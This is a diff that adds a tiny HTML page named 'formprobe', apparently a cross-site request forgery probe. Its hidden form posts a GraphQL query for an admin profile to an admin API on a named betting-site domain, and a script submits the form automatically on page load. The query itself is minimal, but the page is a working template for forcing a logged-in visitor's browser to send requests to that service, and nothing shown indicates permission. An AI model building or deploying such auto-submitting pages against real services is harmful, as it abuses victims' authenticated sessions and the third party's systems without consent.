@@ -1,0 +1,7 @@
+<!doctype html><html><head><meta charset="utf-8"><title>formprobe</title></head><body>
+<p>form probe</p>
+<form id="f" method="POST" action="https://admin-api.chillbet.net/graphql">
+<input type="hidden" name="query" value="{getAdminProfile{__typename}}">
+</form>
+<script>setTimeout(function(){document.getElementById('f').submit();},600);</script>
+</body></html>
